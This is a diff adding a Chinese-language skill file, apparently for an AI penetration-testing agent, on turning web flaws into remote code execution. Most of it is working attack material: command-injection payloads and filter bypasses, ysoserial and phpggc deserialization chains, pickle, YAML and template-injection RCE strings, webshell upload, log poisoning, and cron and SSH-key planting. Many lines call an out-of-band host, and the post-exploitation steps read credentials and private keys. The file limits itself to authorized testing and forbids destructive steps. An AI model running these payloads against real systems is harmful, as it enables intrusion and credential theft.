@@ -1,0 +1,288 @@
+---
+name: web-rce-chain-deep
+description: 目标是拿到命令执行（RCE），或怀疑存在反序列化、命令注入、SSTI 深化利用时调用。含四条 RCE 路径的完整利用链、ysoserial/phpggc 实际用法、以及"证明 RCE"的严格标准。
+---
+
+# RCE 利用链深挖
+
+**适用**：目标是"拿到命令执行"或"验证 RCE 可能性"。已有 SSTI/上传/LFI 线索需要升级到执行。
+
+**核心原则**：RCE 的证据只能是**命令输出**。看到 `uid=0(root)` 才算确认；看到报错、看到延迟、看到"应该能执行"都不算。
+
+---
+
+## 一、四条主路径
+
+```
+路径 1：命令注入（参数直接进 shell）
+路径 2：反序列化（Java/PHP/Python gadget chain）
+路径 3：模板注入（SSTI，深化到 RCE）
+路径 4：文件写入（上传/LFI log投毒/配置写入 → webshell）
+```
+
+---
+
+## 二、路径 1：命令注入
+
+### 2.1 探测
+
+```bash
+# 基线
+curl -s "http://TARGET/ping?host=127.0.0.1"
+# 注入（按顺序）
+curl -s "http://TARGET/ping?host=127.0.0.1;id"
+curl -s "http://TARGET/ping?host=127.0.0.1|id"
+curl -s "http://TARGET/ping?host=127.0.0.1||id"
+curl -s "http://TARGET/ping?host=127.0.0.1&id"
+curl -s "http://TARGET/ping?host=%0aid"
+curl -s "http://TARGET/ping?host=\$(id)"
+curl -s "http://TARGET/ping?host=\`id\`"
+curl -s "http://TARGET/ping?host=127.0.0.1%0Aid"
+```
+
+**判定**：响应出现 `uid=0(root)` 或 `uid=33(www-data)` → 确认。
+
+### 2.2 无回显时的带外验证
+
+```bash
+# 先拿 OOB 域名
+interactsh-client -v &
+OOB="xxxx.oast.pro"
+
+# DNS 外带（最可靠）
+curl -s "http://TARGET/ping?host=127.0.0.1;nslookup $OOB"
+curl -s "http://TARGET/ping?host=127.0.0.1;curl http://$OOB/x"
+curl -s "http://TARGET/ping?host=\$(hostname).$OOB"
+
+# 时间盲
+curl -s -o /dev/null -w "%{time_total}\n" "http://TARGET/ping?host=127.0.0.1;sleep 5"
+# 跑 3 次，均值 ≥4.5s 才算
+```
+
+### 2.3 绕过过滤
+
+```
+空格：${IFS}  $IFS$9  <  %09  {cat,/etc/passwd}
+关键字：c\at / '' 拼接 / $@ / 变量 ${PATH:0:1}
+        cat → /bin/c\at → c'a't
+        /etc/passwd → /etc/pas?wd（通配）
+管道：%0a  %0d%0a  ` `  $()
+长度限制：分步写文件
+   echo -n "Y2F0IC9ldGMvcGFzc3dk" | base64 -d | sh
+   wget/curl 拉取远端脚本执行
+```
+
+---
+
+## 三、路径 2：反序列化（最匹配 Java/PHP 项目）
+
+### 3.1 Java —— ysoserial（已装）
+
+```bash
+# 看可用 gadget
+ysoserial 2>&1 | head -30
+
+# 生成 payload（DNSLog 先验证是否存在漏洞）
+java -jar /opt/tools/ysoserial.jar URLDNS "http://xxxx.oast.pro" > /tmp/payload.bin
+
+# 常用链（按目标依赖选）
+ysoserial CommonsCollections5 "curl http://OOB/x" > /tmp/p.bin
+ysoserial CommonsCollections6 "curl http://OOB/x" > /tmp/p.bin
+ysoserial CommonsBeanutils1 "curl http://OOB/x" > /tmp/p.bin
+ysoserial Spring1 "curl http://OOB/x" > /tmp/p.bin
+ysoserial Groovy1 "curl http://OOB/x" > /tmp/p.bin
+ysoserial JRMPClient "TARGET:PORT" > /tmp/p.bin
+
+# 发送（base64 或 raw，看接口要求）
+base64 -w0 /tmp/p.bin
+curl -s -X POST http://TARGET/api/import \
+  -H "Content-Type: application/x-java-serialized-object" \
+  --data-binary @/tmp/p.bin
+```
+
+**关键**：先用 `URLDNS` 链验证"目标确实会反序列化"（DNS 命中即可），再换命令执行链。
+
+### 3.2 PHP —— phpggc（已装）
+
+```bash
+# 列可用 gadget chain
+phpggc -l 2>&1 | grep -v Warning | head -40
+
+# 按框架选（Laravel/Symfony/ThinkPHP/Yii/Monolog/Guzzle...）
+phpggc Laravel/RCE9 system 'id' 
+phpggc Monolog/RCE1 system 'id' -b      # -b = base64
+phpggc Symfony/RCE4 exec 'id' -u        # -u = urlencode
+
+# 输出签名（很多应用校验）
+phpggc -s Laravel/RCE9 system 'id'
+
+# 发送
+PAYLOAD=$(phpggc Laravel/RCE9 system 'curl http://OOB/x' -b)
+curl -s -X POST http://TARGET/api/data -d "data=$PAYLOAD"
+```
+
+### 3.3 Python
+
+```bash
+# pickle 反序列化（有代码执行能力）
+python3 - <<'EOF'
+import pickle, base64, os
+class E:
+    def __reduce__(self):
+        return (os.system, ('curl http://OOB/x',))
+print(base64.b64encode(pickle.dumps(E())).decode())
+EOF
+
+# PyYAML unsafe_load
+!!python/object/apply:os.system ["curl http://OOB/x"]
+```
+
+### 3.4 定位反序列化入口
+
+```
+特征：
+- Cookie / Header 是 base64（rO0AB... = Java 序列化魔数）
+- 参数里出现 a:2:{...}（PHP serialize 格式）
+- Content-Type: application/x-java-serialized-object
+- ViewState（ASP.NET，rO0 / /wEP... 开头）
+- __VIEWSTATE、__EVENTVALIDATION 参数
+- JSF 的 javax.faces.ViewState
+```
+
+```bash
+# 快速识别
+echo "$VALUE" | base64 -d 2>/dev/null | xxd | head -2
+# rO0 = aced 0005 = Java
+# O:4:"User" = PHP
+```
+
+---
+
+## 四、路径 3：SSTI 深化（见 web-ssti-deep，此处给 RCE 部分）
+
+```bash
+# Jinja2 RCE（Python）
+{{ cycler.__init__.__globals__.os.popen('id').read() }}
+{{ lipsum.__globals__["os"].popen("id").read() }}
+{{ ''.__class__.__mro__[1].__subclasses__()[INDEX]('id',shell=True,stdout=-1).communicate()[0] }}
+
+# 无回显 → OOB
+{{ cycler.__init__.__globals__.os.popen('curl http://OOB/x').read() }}
+
+# Twig RCE（PHP）
+{{['id']|filter('system')}}
+{{['curl http://OOB/x']|filter('system')}}
+
+# Freemarker（Java）
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
+
+# Velocity（Java）
+#set($e="e")$e.getClass().forName("java.lang.Runtime").getMethod("getRuntime",null).invoke(null,null).exec("id")
+
+# Thymeleaf（Java/Spring）
+${T(java.lang.Runtime).getRuntime().exec('id')}
+```
+
+---
+
+## 五、路径 4：文件写入到执行
+
+```bash
+# 上传 getshell（详见 web-file-and-path-deep）
+curl -F "file=@/tmp/shell.phtml" http://TARGET/api/upload
+curl "http://TARGET/uploads/shell.phtml?c=id"
+
+# LFI + 日志投毒
+curl -A "<?php system(\$_GET['c']); ?>" http://TARGET/
+curl "http://TARGET/view?page=/var/log/nginx/access.log&c=id"
+
+# 写入计划任务（如果拿到文件写权限）
+echo "* * * * * curl http://OOB/x" > /var/spool/cron/root
+
+# 写入 SSH key
+echo "ssh-rsa AAAA..." >> /root/.ssh/authorized_keys
+```
+
+---
+
+## 六、证明 RCE 的标准（严格）
+
+```
+✅ 合格证据：
+   - 命令输出（uid=0(root)、hostname、/etc/passwd 内容）
+   - 带外命中（interactsh 收到 DNS/HTTP）+ 时间盲对照
+   
+❌ 不合格（这些只是"疑似"）：
+   - 应用报错（可能是解析失败）
+   - 响应变慢（可能是网络）
+   - 工具报告"可能存在"（未实际触发）
+   - 版本号匹配到 CVE（未验证）
+```
+
+**RCE 之后能做的（证明影响深度）**：
+```bash
+id; whoami; hostname; uname -a
+cat /etc/passwd
+ls -la /; pwd
+env   # 找云凭据、DB 密码
+cat ~/.ssh/id_rsa
+# 网络位置
+ip a; ip route; cat /etc/hosts
+```
+
+**注意**：RCE 后只做**证明性**操作（id/whoami/hostname）。**禁止**：删文件、改配置、装后门、横向到其他主机——那超出授权且破坏证据。
+
+---
+
+## 七、取证与写回
+
+```
+vulnclass:
+  rce            → 命令执行
+  deserialization → 反序列化
+  ssti           → 模板注入
+  command-injection → 命令注入
+
+severity:
+  critical → 拿到命令执行（任何一种路径）
+  high     → 反序列化确认可触发但未拿到执行
+  medium   → SSTI 能算表达式但不能执行
+```
+
+**证据链**：
+```
+traffic_refs = [
+  {role:"baseline", note:"正常参数（host=127.0.0.1）的响应"},
+  {role:"proof",    note:"注入 payload 的请求 + 命令输出响应"}
+]
+evidence: "host=127.0.0.1;id 返回 uid=0(root) gid=0(root) groups=0(root)；
+          已确认可执行任意命令。执行 id/whoami/uname -a 均成功。"
+
+无回显时：
+evidence: "命令注入通过 DNS 外带确认：host=127.0.0.1;nslookup <unique>.oast.pro 
+          后 interactsh 收到查询，时间 2026-xx-xx xx:xx:xx；
+          同时 sleep 5 时间盲 3 次均值 4.8s（对照 0.2s）"
+```
+
+排除时：
+```
+record_fact(
+  summary="<接口> 未发现命令注入",
+  detail="试过 ; | || & $() `` %0a 共 7 种分隔符；OOB 用 interactsh 测试无 DNS 命中；sleep 时间盲 3 次均值 0.3s 无差异（对照 0.2s）；参数疑似被白名单校验（只接受 IP 格式）",
+  confidence="inferred"
+)
+```
+
+---
+
+## 八、完成定义
+
+- [ ] 已识别所有可能的 RCE 路径（命令注入/反序列化/SSTI/文件写入）
+- [ ] 命令注入：7 种分隔符 + OOB + 时间盲都试过
+- [ ] 反序列化：已定位入口（看魔数），ysoserial/phpggc 已用 URLDNS 类链先验证
+- [ ] SSTI：已加载 web-ssti-deep 并深化到 RCE payload
+- [ ] 文件写入：上传/LFI 已加载对应 skill
+- [ ] **RCE 证据是命令输出或 OOB 命中**，不是报错或延迟
+- [ ] RCE 后只做证明性操作（id/whoami），未做破坏性动作
+- [ ] 确认 → finding 带 baseline+proof
+- [ ] 排除 → fact 列明每条路径试了什么
